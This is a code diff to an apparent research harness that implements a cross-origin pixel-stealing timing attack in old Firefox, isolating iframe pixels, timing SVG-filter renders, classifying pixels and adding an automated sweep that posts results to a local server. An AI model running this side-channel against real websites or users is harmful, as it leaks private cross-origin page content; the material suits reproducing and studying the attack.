@@ -1,4 +1,5 @@
-// only functions and stuff that are supported Firefox 27
+// only functions and stuff that are supported Firefox 27 (ES5: var, no arrow
+// functions, no fetch/Promise/template strings).
 
 function $(id) { return document.getElementById(id); }
 
@@ -9,6 +10,10 @@ var calibrated = false;   // true once the calibrated test found a usable gap
 var threshold = null;     // midpoint between calibrated black/white means
 var subnormalFilter = 'url(#subnormalFilter)';
 
+var SIZE = 8;             // grid is SIZE x SIZE; overwritten by the manifest
+var GRID = SIZE * SIZE;
+var manifest = null;      // {runId, size, ids:[...]} from the attacker origin
+
 var results = {
   runId: (typeof fixtureRunId !== 'undefined') ? fixtureRunId : null,
   userAgent: navigator.userAgent,
@@ -17,17 +22,22 @@ var results = {
   scan: []            // [{x, y, area, timings: [...], mean, guess}]
 };
 
-// Build the 64-cell grid UI
 var cells = [];
-(function buildGrid() {
+
+// Build the SIZE*SIZE grid UI
+function buildGrid() {
+  var grid = $('grid');
+  grid.innerHTML = '';
+  cells = [];
+  grid.style.width = (SIZE * 28) + 'px';
   var i;
-  for (i = 0; i < 64; i++) {
+  for (i = 0; i < GRID; i++) {
     var cell = document.createElement('span');
     cell.textContent = '?';
-    $('grid').appendChild(cell);
+    grid.appendChild(cell);
     cells.push(cell);
   }
-})();
+}
 
 // Average of an array of numbers
 function mean(values) {
@@ -43,18 +53,18 @@ function settings() {
 
 function clamp(value, lo, hi) { return Math.max(lo, Math.min(hi, value)); }
 
-// Pixel isolation + enlargement (the paper's step 1): 
-// positions cross-origin iframe so the chosen (x, y) pixel sits in the 1x1 clip window, 
+// Pixel isolation + enlargement (the paper's step 1):
+// positions cross-origin iframe so the chosen (x, y) pixel sits in the 1x1 clip window,
 // then scales that clipped view up to the enlarged inspection area
 function selectPixel() {
   ['x', 'y'].forEach(function (axis) {
-    $(axis).value = clamp(Math.floor(Number($(axis).value) || 0), 0, 7);
+    $(axis).value = clamp(Math.floor(Number($(axis).value) || 0), 0, SIZE - 1);
   });
   var x = Number($('x').value), y = Number($('y').value);
   $('victim').style.left = (-x) + 'px';
   $('victim').style.top = (-y) + 'px';
   cells.forEach(function (cell, i) {
-    if (i === y * 8 + x) cell.classList.add('selected');
+    if (i === y * SIZE + x) cell.classList.add('selected');
     else cell.classList.remove('selected');
   });
   var area = settings().area;
@@ -66,12 +76,31 @@ function selectPixel() {
 function controls() {
   ['x', 'y', 'area', 'samples'].forEach(function (id) { $(id).disabled = busy; });
   $('scan').disabled = busy || !loaded || !calibrated;
+  $('sweep').disabled = busy || !loaded || !manifest;
   $('calibrate').disabled = busy || !loaded;
   $('stop').disabled = !busy;
   $('exportBtn').disabled = busy || (!results.calibration && results.scan.length === 0);
 }
 
-// Loads the victim into the iframe and resets the UI for another run
+// One-shot "wait for the next victim load" hook used by the sweep.
+var pendingVictimCb = null;
+var pendingVictimTimer = null;
+
+function loadVictimPattern(id, done) {
+  loaded = false;
+  if (pendingVictimTimer) { clearTimeout(pendingVictimTimer); }
+  pendingVictimCb = function () {
+    if (pendingVictimTimer) { clearTimeout(pendingVictimTimer); pendingVictimTimer = null; }
+    done(null);
+  };
+  pendingVictimTimer = setTimeout(function () {
+    pendingVictimCb = null; pendingVictimTimer = null;
+    done(new Error('Victim load timed out for pattern ' + id + '.'));
+  }, 5000);
+  $('victim').src = 'http://127.0.0.1:8001/?id=' + encodeURIComponent(id);
+}
+
+// Loads the default victim pattern into the iframe and resets the UI
 function loadVictim() {
   loaded = false;
   controls();
@@ -84,7 +113,7 @@ function loadVictim() {
   $('status').textContent = 'Not calibrated. Run the calibration before scanning.';
 }
 
-// Cross-origin check: once the victim signals it's ready, try to read its DOM. 
+// Cross-origin check: once the victim signals it's ready, try to read its DOM.
 // Need to fail #sanitycheck
 window.addEventListener('message', function (event) {
   var origin = 'http://127.0.0.1:8001';
@@ -97,6 +126,7 @@ window.addEventListener('message', function (event) {
   $('boundary').textContent = 'Cross-origin check: DOM ' + (readable ? 'unexpectedly readable — stopped' : 'access blocked, as expected') + '.';
   selectPixel();
   controls();
+  if (pendingVictimCb) { var cb = pendingVictimCb; pendingVictimCb = null; cb(); }
 });
 
 // Paper's steps 2 + timing): Elapsed time is how long that filtered render took
@@ -131,11 +161,25 @@ function timesSeries(n, iterFn, done) {
   step();
 }
 
+// Run an async iterator over a list, one item at a time (no Promises).
+function eachSeries(list, iterFn, done) {
+  var i = 0;
+  function step() {
+    if (i >= list.length) { done(null); return; }
+    var item = list[i++];
+    iterFn(item, function (err) {
+      if (err) { done(err); return; }
+      step();
+    });
+  }
+  step();
+}
+
 function warmUp(done) {
   timesSeries(5, function (i, cb) { sampleFiltered($('inspection'), cb); }, function (err) { done(err); });
 }
 
-// Calibration: time known black and white with the subnormal filter, and use the midpoint of their 
+// Calibration: time known black and white with the subnormal filter, and use the midpoint of their
 // average times as the black/white threshold.
 function runCalibration(done) {
   var count = settings().samples;
@@ -192,26 +236,21 @@ function runCalibration(done) {
   });
 }
 
-// The actual pixel-stealing scan: for each of the victim pixels, isolate + enlarge it, time it with the subnormal filter,
-// and classify it as black/white by comparing against the calibrated threshold -> recovers a pixel value
-function runScan(done) {
-  if (!calibrated || threshold === null) { done(new Error('Run the self-test first.')); return; }
-  var count = settings().samples;
-  var area = settings().area;
+// Core scan: isolate + enlarge + time each of the SIZE*SIZE pixels, classify by
+// threshold, update the grid, and hand back the scan array.
+function scanPixels(count, done) {
   cells.forEach(function (cell) { cell.textContent = '?'; cell.className = ''; });
-  results.scan = [];
-
-  timesSeries(64, function (i, cbPixel) {
-    $('x').value = i % 8;
-    $('y').value = Math.floor(i / 8);
+  var scan = [];
+  timesSeries(GRID, function (i, cbPixel) {
+    $('x').value = i % SIZE;
+    $('y').value = Math.floor(i / SIZE);
     selectPixel();
-    $('status').textContent = 'Scanning pixel ' + (i + 1) + '/64…';
     timesSeries(count, function (j, cbSample) { sampleFiltered($('inspection'), cbSample); }, function (err, timings) {
       if (err) { cbPixel(err); return; }
       var pixelMean = mean(timings);
       var guess = pixelMean > threshold ? 'white' : 'black';
-      results.scan.push({
-        x: i % 8, y: Math.floor(i / 8), area: area,
+      scan.push({
+        x: i % SIZE, y: Math.floor(i / SIZE), area: settings().area,
         timings: timings, mean: pixelMean, guess: guess
       });
       cells[i].classList.add('sampled');
@@ -221,20 +260,113 @@ function runScan(done) {
     });
   }, function (err) {
     if (err) { done(err); return; }
-    var means = results.scan.map(function (p) { return p.mean; });
-    $('summary').textContent = results.scan.length + ' pixels scanned; mean render time ' + mean(means).toFixed(2) +
-      ' ms.';
+    done(null, scan);
+  });
+}
+
+// Manual single-pattern scan (button 2).
+function runScan(done) {
+  if (!calibrated || threshold === null) { done(new Error('Run the self-test first.')); return; }
+  var count = settings().samples;
+  $('status').textContent = 'Scanning ' + GRID + ' pixels…';
+  scanPixels(count, function (err, scan) {
+    if (err) { done(err); return; }
+    results.scan = scan;
+    var means = scan.map(function (p) { return p.mean; });
+    $('summary').textContent = scan.length + ' pixels scanned; mean render time ' + mean(means).toFixed(2) + ' ms.';
     done(null);
   });
 }
 
-function postResults() {
+function postRecord(record) {
   try {
     var xhr = new XMLHttpRequest();
     xhr.open('POST', '/results', true);
     xhr.setRequestHeader('Content-Type', 'application/json');
-    xhr.send(JSON.stringify(results));
+    xhr.send(JSON.stringify(record));
   } catch (error) { }
+}
+
+function postResults() { postRecord(results); }
+
+// Automated sweep: for each inspection area, recalibrate, then scan every
+// pattern in the manifest and POST one labeled record per (pattern, area).
+function sweepAreas() {
+  var opts = $('area').options;
+  var areas = [];
+  var i;
+  for (i = 0; i < opts.length; i++) { areas.push(Number(opts[i].value)); }
+  return areas;
+}
+
+function runSweep() {
+  if (busy || !loaded) return;
+  if (!manifest || !manifest.ids || !manifest.ids.length) {
+    $('status').textContent = 'No manifest; start serve.py with --patterns to enable the sweep.';
+    return;
+  }
+  var count = settings().samples;
+  if (!(count >= 1 && count <= 100 && Math.floor(count) === count)) {
+    $('status').textContent = 'Choose 1–100 samples per pixel.';
+    return;
+  }
+  busy = true;
+  stopped = false;
+  controls();
+  var areas = sweepAreas();
+  var totalPatterns = manifest.ids.length;
+
+  eachSeries(areas, function (area, cbArea) {
+    if (stopped) { cbArea(new Error('Stopped.')); return; }
+    $('area').value = String(area);
+    selectPixel();
+    var rect = $('inspection').getBoundingClientRect();
+    if (rect.top < 0 || rect.left < 0 || rect.bottom > innerHeight || rect.right > innerWidth) {
+      cbArea(new Error('Inspection area ' + area + 'px is off-screen; enlarge the window and retry.'));
+      return;
+    }
+    $('status').textContent = 'Area ' + area + ': warming up…';
+    warmUp(function (err) {
+      if (err) { cbArea(err); return; }
+      runCalibration(function (err) {
+        if (err) { cbArea(err); return; }
+        if (!calibrated) {
+          $('status').textContent = 'Area ' + area + ': calibration gap too small; skipping this area.';
+          cbArea(null);
+          return;
+        }
+        var cal = results.calibration;
+        var patternIndex = 0;
+        eachSeries(manifest.ids, function (id, cbPat) {
+          if (stopped) { cbPat(new Error('Stopped.')); return; }
+          patternIndex++;
+          $('status').textContent = 'Area ' + area + ' — pattern ' + patternIndex + '/' + totalPatterns + '…';
+          loadVictimPattern(id, function (err) {
+            if (err) { cbPat(err); return; }
+            scanPixels(count, function (err, scan) {
+              if (err) { cbPat(err); return; }
+              postRecord({
+                runId: results.runId,
+                patternId: id,
+                area: area,
+                samples: count,
+                userAgent: navigator.userAgent,
+                calibration: cal,
+                scan: scan
+              });
+              cbPat(null);
+            });
+          });
+        }, cbArea);
+      });
+    });
+  }, function (err) {
+    $('status').textContent = err ? err.message
+      : 'Sweep done: ' + totalPatterns + ' patterns × ' + areas.length + ' areas. Run score.py to aggregate.';
+    $('patch').style.display = 'none';
+    busy = false;
+    controls();
+  });
 }
 
 function refreshExport() {
@@ -242,23 +374,6 @@ function refreshExport() {
   $('resultsJson').value = json;
   return json;
 }
-
-$('exportBtn').onclick = function () {
-  var json = refreshExport();
-  try {
-    var blob = new Blob([json], { type: 'application/json' });
-    var url = URL.createObjectURL(blob);
-    var a = document.createElement('a');
-    a.href = url;
-    a.download = 'results-' + Date.now() + '.json';
-    document.body.appendChild(a);
-    a.click();
-    document.body.removeChild(a);
-    setTimeout(function () { URL.revokeObjectURL(url); }, 1000);
-  } catch (error) {
-  }
-};
-
 
 function run(kind) {
   if (busy || !loaded) return;
@@ -295,9 +410,57 @@ function run(kind) {
   }
 }
 
-['x', 'y', 'area'].forEach(function (id) { $(id).onchange = selectPixel; });
-$('calibrate').onclick = function () { run('baseline'); };
-$('scan').onclick = function () { run('scan'); };
-$('stop').onclick = function () { stopped = true; };
-document.addEventListener('visibilitychange', function () { if (document.hidden) stopped = true; });
-loadVictim();
+// Fetch the opaque pattern manifest (ids only — no labels, no pixels) so the
+// sweep knows how many patterns to iterate and which ids to request.
+function fetchManifest(done) {
+  try {
+    var xhr = new XMLHttpRequest();
+    xhr.open('GET', '/manifest.json', true);
+    xhr.onreadystatechange = function () {
+      if (xhr.readyState !== 4) return;
+      if (xhr.status >= 200 && xhr.status < 300) {
+        try { done(null, JSON.parse(xhr.responseText)); }
+        catch (e) { done(e); }
+      } else {
+        done(new Error('manifest HTTP ' + xhr.status));
+      }
+    };
+    xhr.send();
+  } catch (error) { done(error); }
+}
+
+function wireControls() {
+  ['x', 'y', 'area'].forEach(function (id) { $(id).onchange = selectPixel; });
+  $('calibrate').onclick = function () { run('baseline'); };
+  $('scan').onclick = function () { run('scan'); };
+  $('sweep').onclick = runSweep;
+  $('stop').onclick = function () { stopped = true; };
+  $('exportBtn').onclick = function () {
+    var json = refreshExport();
+    try {
+      var blob = new Blob([json], { type: 'application/json' });
+      var url = URL.createObjectURL(blob);
+      var a = document.createElement('a');
+      a.href = url;
+      a.download = 'results-' + Date.now() + '.json';
+      document.body.appendChild(a);
+      a.click();
+      document.body.removeChild(a);
+      setTimeout(function () { URL.revokeObjectURL(url); }, 1000);
+    } catch (error) {
+    }
+  };
+  document.addEventListener('visibilitychange', function () { if (document.hidden) stopped = true; });
+}
+
+// Startup: load the manifest (if present), size the grid, wire up, load victim.
+fetchManifest(function (err, m) {
+  if (!err && m) {
+    manifest = m;
+    if (m.size) { SIZE = m.size; GRID = SIZE * SIZE; }
+    if (results.runId == null && m.runId) { results.runId = m.runId; }
+  }
+  buildGrid();
+  wireControls();
+  loadVictim();
+});
